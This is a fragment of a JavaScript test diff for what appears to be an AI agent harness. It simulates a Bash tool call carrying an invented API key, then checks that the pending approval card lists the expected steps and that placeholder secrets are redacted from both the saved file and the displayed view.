+  e.t3.tool("u1", "Bash", { command: "export API_KEY=InventedKey0123456789abcdef && ./run.sh" });
+  await e.tick(1);
+  e.later(50 * MIN);
+  await e.tick(2);
+  const [card] = e.items("asking");
+  assert.deepEqual(card.look.steps, ["a command: curl", "a command: mysql", "the tool Bash"]);
+  const onDisk = fs.readFileSync(e.file, "utf8"), shown = JSON.stringify(e.p.view());
+  for (const secret of ["sk-invented-0123456789", "InventedPassw0rd", "InventedKey0123456789"]) assert.ok(!onDisk.includes(secret) && !shown.includes(secret), secret);
   lawful(e);
 });
